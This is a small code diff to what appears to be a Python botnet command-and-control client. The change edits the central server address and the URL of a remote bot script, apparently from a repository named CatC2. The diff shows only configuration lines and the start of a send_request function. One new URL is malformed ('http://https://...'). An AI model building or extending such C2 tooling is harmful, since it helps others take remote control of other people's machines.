@@ -5,8 +5,8 @@ import subprocess
 import sys
 
 # Define the central server URL
-CENTRAL_SERVER_URL = 'http://192.168.8.119:80'
-BOT_SCRIPT_URL = 'http://dotbatman.bot.io/'
+CENTRAL_SERVER_URL = 'http://192.168.8.119'
+BOT_SCRIPT_URL = 'http://https://github.com/dotbatmann/CatC2/blob/main/bot.py/'
 
 def send_request(command):
     try:
